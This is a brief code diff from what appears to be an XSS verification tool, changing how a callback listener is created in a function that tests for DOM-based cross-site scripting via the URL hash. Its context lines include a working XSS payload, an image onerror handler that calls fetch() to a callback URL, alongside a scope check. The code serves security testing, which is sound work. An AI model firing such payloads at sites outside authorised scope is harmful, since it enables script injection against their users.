@@ -18,7 +18,7 @@ def verify_dom_based_xss_via_hash(base_url: str, timeout_ms: int = 5000) -> dict
     check_allowed(base_url)
 
     token = secrets.token_hex(8)
-    listener = CallbackListener()
+    listener = CallbackListener(origin="browser")
     listener.start()
 
     payload = f"<img src=x onerror=\"fetch('{listener.callback_url}/{token}')\">"
